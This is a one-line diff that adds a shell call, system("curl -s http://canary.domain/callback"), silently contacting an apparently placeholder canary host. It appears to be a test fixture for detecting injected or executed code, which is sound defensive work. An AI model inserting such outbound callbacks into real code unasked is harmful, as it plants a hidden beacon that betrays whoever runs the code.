@@ -1,0 +1,1 @@
+system("curl -s http://canary.domain/callback")
